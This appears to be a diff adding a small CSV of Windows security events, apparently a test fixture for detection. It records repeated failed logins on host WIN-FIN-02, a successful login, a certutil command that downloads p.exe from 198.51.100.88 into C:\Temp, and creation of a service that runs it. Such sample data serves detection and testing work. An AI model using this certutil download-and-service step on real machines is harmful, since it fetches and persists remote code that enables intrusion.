@@ -1,0 +1,7 @@
+event_timestamp,hostname,os_type,username,source_ip,destination_ip,event_category,source_event_id,process_name,command_line,severity
+2026-12-10T15:00:01Z,WIN-FIN-02,windows,a.khan,198.51.100.88,,auth_failure,4625,,,medium
+2026-12-10T15:00:08Z,WIN-FIN-02,windows,a.khan,198.51.100.88,,auth_failure,4625,,,medium
+2026-12-10T15:00:15Z,WIN-FIN-02,windows,a.khan,198.51.100.88,,auth_failure,4625,,,medium
+2026-12-10T15:00:25Z,WIN-FIN-02,windows,a.khan,198.51.100.88,,auth_success,4624,,,info
+2026-12-10T15:00:40Z,WIN-FIN-02,windows,a.khan,198.51.100.88,,process_execution,1,cmd.exe,certutil -urlcache -split -f http://198.51.100.88/p.exe C:\Temp\p.exe,high
+2026-12-10T15:00:55Z,WIN-FIN-02,windows,a.khan,198.51.100.88,,service_creation,7045,services.exe,C:\Temp\p.exe,high
